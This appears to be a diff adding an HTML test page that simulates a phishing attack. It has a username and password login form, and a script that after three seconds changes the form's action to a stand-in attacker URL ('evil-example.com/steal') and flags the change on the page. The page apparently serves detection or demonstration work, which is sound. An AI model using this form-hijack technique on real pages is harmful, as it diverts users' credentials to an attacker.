@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Dynamic Attack Test</title>
+</head>
+<body>
+
+<h1>Dynamic Phishing Simulation</h1>
+
+<form id="loginForm" action="/login">
+
+    <input type="text" placeholder="Username"><br><br>
+
+    <input type="password" placeholder="Password"><br><br>
+
+    <button type="submit">
+        Login
+    </button>
+
+</form>
+
+<p id="status">
+    Status: Safe
+</p>
+
+<script>
+
+setTimeout(() => {
+
+    document
+        .getElementById("loginForm")
+        .setAttribute(
+            "action",
+            "https://evil-example.com/steal"
+        );
+
+    document
+        .getElementById("status")
+        .innerText =
+        "Status: Form action changed to suspicious domain.";
+
+}, 3000);
+
+</script>
+
+</body>
+</html>
